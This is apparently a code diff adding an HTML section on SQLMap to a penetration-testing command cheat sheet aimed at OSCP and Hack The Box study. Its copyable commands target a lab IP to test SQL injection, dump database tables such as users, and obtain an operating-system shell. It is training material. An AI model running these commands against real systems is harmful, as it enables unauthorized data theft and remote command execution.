@@ -1,0 +1,38 @@
+<section class="tool-section" id="sqlmap" data-category="Exploitation">
+  <div class="section-header">
+    <div class="section-icon">💉</div>
+    <div class="section-title-wrap">
+      <div class="section-cat">Exploitation</div>
+      <h1 class="section-title">SQLMap</h1>
+      <div class="section-desc">Automated SQL injection detection and exploitation. Supports MySQL, MSSQL, Oracle, PostgreSQL, SQLite, and more.</div>
+      <div class="section-badges"><span class="badge badge-oscp">OSCP</span><span class="badge badge-htb">HTB</span><span class="badge badge-cpts">CPTS</span></div>
+    </div>
+  </div>
+  <div class="card-grid">
+    <div class="cmd-card" data-cmd="sqlmap -u 'http://10.10.10.10/page?id=1' --batch" data-desc="Basic GET parameter injection test">
+      <div class="cmd-card-header"><span class="cmd-label">Basic GET Injection</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,\"sqlmap -u 'http://10.10.10.10/page?id=1' --batch\")">copy</button></div></div>
+      <div class="cmd-body"><div class="cmd-code">sqlmap -u 'http://10.10.10.10/page?id=1' --batch</div><div class="cmd-desc"><code>--batch</code> accepts all defaults automatically. Tests the <code>id</code> parameter for all injection types. First step when you suspect SQLi.</div></div>
+    </div>
+    <div class="cmd-card" data-cmd="sqlmap -u 'http://10.10.10.10/page?id=1' --dbs --batch" data-desc="Enumerate databases">
+      <div class="cmd-card-header"><span class="cmd-label">⭐ Enumerate Databases</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,\"sqlmap -u 'http://10.10.10.10/page?id=1' --dbs --batch\")">copy</button></div></div>
+      <div class="cmd-body"><div class="cmd-code">sqlmap -u 'http://10.10.10.10/page?id=1' --dbs --batch
+# Then get tables:
+sqlmap -u '...' -D dbname --tables --batch
+# Then dump:
+sqlmap -u '...' -D dbname -T users --dump --batch</div><div class="cmd-desc">Progressive enumeration: databases → tables → dump data. Always save results with <code>--output-dir</code>.</div></div>
+    </div>
+    <div class="cmd-card" data-cmd="sqlmap -r request.txt --batch --level=5 --risk=3" data-desc="Inject from Burp request file">
+      <div class="cmd-card-header"><span class="cmd-label">Burp Request File</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'sqlmap -r request.txt --batch --level=5 --risk=3')">copy</button></div></div>
+      <div class="cmd-body"><div class="cmd-code">sqlmap -r request.txt --batch --level=5 --risk=3</div><div class="cmd-desc">Save request from Burp (Right-click → Save item), feed to sqlmap. <code>--level 5 --risk 3</code> for thorough testing. Mark injection point with <code>*</code> in request file.</div></div>
+    </div>
+    <div class="cmd-card" data-cmd="sqlmap -u 'http://10.10.10.10/page?id=1' --os-shell --batch" data-desc="Get OS shell via SQLi">
+      <div class="cmd-card-header"><span class="cmd-label">OS Shell via SQLi</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,\"sqlmap -u 'http://10.10.10.10/page?id=1' --os-shell --batch\")">copy</button></div></div>
+      <div class="cmd-body"><div class="cmd-code">sqlmap -u 'http://10.10.10.10/page?id=1' --os-shell --batch</div><div class="cmd-desc">Attempt OS command execution. Works best with MSSQL (xp_cmdshell) or MySQL with FILE privilege. <code>--sql-shell</code> for interactive SQL.</div></div>
+    </div>
+    <div class="cmd-card" data-cmd="sqlmap -u 'http://10.10.10.10/login' --data='user=admin&pass=test' --batch" data-desc="POST form injection testing">
+      <div class="cmd-card-header"><span class="cmd-label">POST Form Injection</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,\"sqlmap -u 'http://10.10.10.10/login' --data='user=admin&pass=test' --batch\")">copy</button></div></div>
+      <div class="cmd-body"><div class="cmd-code">sqlmap -u 'http://10.10.10.10/login' \
+  --data='user=admin&pass=test' --batch</div><div class="cmd-desc">Test POST parameters. Add <code>-p user</code> to test specific parameter. Add cookies with <code>--cookie='session=abc'</code> for authenticated testing.</div></div>
+    </div>
+  </div>
+</section>
